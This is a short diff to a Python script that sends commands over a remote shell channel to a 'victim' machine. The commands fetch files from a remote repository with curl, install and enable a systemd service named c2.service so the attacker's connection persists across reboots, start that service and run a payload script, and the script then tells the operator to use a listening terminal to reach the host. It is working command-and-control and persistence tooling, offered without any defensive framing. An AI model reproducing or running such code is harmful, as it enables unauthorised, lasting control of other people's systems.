@@ -43,21 +43,18 @@ try:
     shell_channel.send((f"curl -O {config_link}").encode())
     time.sleep(1)
 
-    service_link = f"{repo_path}/main/c2.service\n"
-    shell_channel.send((f"sudo curl -fsSL -o /etc/systemd/system/script.service {service_link}").encode())
-    time.sleep(1)
 
     # add victim connection to run on boot
     shell_channel.send(b"sudo systemctl daemon-reload\n")
-    shell_channel.send(b"sudo systemctl enable script.service\n")
+    shell_channel.send(b"sudo systemctl enable c2.service\n")
 
     time.sleep(2)
     # run payload
-    shell_channel.send(b"sudo systemctl start script.service\n")
-    shell_channel.send(b"journalctl -u script --no-pager\n")
+    shell_channel.send(b"sudo systemctl start c2.service\n")
+    shell_channel.send(b"journalctl -u c2 --no-pager\n")
 
     time.sleep(1)
-    shell_channel.send(b"python payload.py")
+    shell_channel.send(b"python /bin/payload.py")
 
     print("Payload has run, use the listening terminal to access host. Ending start script.")
     time.sleep(3)
